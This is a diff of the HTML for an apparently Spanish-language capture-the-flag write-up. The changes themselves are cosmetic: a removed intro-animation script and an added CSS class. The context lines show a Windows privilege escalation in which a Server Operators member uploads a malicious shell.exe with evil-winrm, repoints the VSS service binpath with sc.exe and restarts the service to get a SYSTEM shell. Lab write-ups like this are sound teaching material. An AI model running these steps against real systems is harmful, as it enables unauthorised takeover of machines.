@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -236,7 +235,7 @@ PS C:\Users\svc-printer\Documents></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Listando los <code class="language-plaintext highlighter-rouge">grupos</code> a los que pertenecemos podemos ver uno bastante inusual y que nos puede servir para escalar <code class="language-plaintext highlighter-rouge">privilegios</code>, este es <code class="language-plaintext highlighter-rouge">Server Operators</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc-printer\Documents> </span><span class="am">Get-ADPrincipalGroupMembership </span><span class="p">svc-printer | </span><span class="am">Select </span><span class="p">Name  
 
 Name
@@ -261,7 +260,7 @@ Saved as: shell.exe</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos <code class="language-plaintext highlighter-rouge">subirlo</code> facilmente con la función <code class="language-plaintext highlighter-rouge">upload</code> incluida con <code class="language-plaintext highlighter-rouge">evil-winrm</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc-printer\Documents> </span><span class="am">upload </span><span class="p">shell.exe
 </span><span class="az">
 Info: Uploading shell.exe to C:\Users\svc-printer\Documents\shell.exe
@@ -274,14 +273,14 @@ PS C:\Users\svc-printer\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora con <code class="language-plaintext highlighter-rouge">sc.exe</code> configuramos el servicio <code class="language-plaintext highlighter-rouge">VSS</code> pasandole como <code class="language-plaintext highlighter-rouge">binpath</code> la ruta absoluta de nuestro archivo <code class="language-plaintext highlighter-rouge">exe</code> malicioso, para cuando se inicie este lo <code class="language-plaintext highlighter-rouge">ejecute</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc-printer\Documents> </span><span class="am">sc.exe </span><span class="p">config VSS binpath="C:\Users\svc-printer\Documents\shell.exe"  
 [SC] ChangeServiceConfig SUCCESS
 PS C:\Users\svc-printer\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Detenemos y corremos de nuevo el <code class="language-plaintext highlighter-rouge">servicio</code> para que en el arranque ejecute el <code class="language-plaintext highlighter-rouge">exe</code>, al hacerlo recibimos una <code class="language-plaintext highlighter-rouge">shell</code> a nuestro listener como <code class="language-plaintext highlighter-rouge">nt authority\system</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc-printer\Documents> </span><span class="am">sc.exe </span><span class="p">stop VSS
 [SC] ControlService FAILED 1062:
 
